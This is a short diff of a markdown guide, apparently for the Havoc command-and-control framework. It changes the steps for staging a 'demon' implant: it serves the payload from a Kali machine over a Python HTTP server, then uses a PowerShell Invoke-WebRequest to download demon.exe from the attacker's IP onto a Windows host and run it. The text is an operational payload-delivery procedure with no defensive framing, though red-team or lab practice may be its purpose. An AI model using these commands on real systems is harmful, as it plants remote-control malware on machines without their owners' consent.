@@ -68,12 +68,12 @@ On kali box, cd to the demon or dll file, then run this
 sudo python3 -m http.server 8080
 ```
 
-On Windows machine run the follow powershell one liner
+In Havoc run the this command 
 ```
-Invoke-Webrequest -URI http://<kali ip>:8080/demon.exe -OutFile <demon payload> or <dll file>
+powershell Invoke-Webrequest -URI http://<kali ip>:8080/demon.exe -OutFile <demon payload> or <dll file>
 ```
 
 If it is an exe file
 ```
-.\<exe file>
+powershell .\<exe file>
 ```
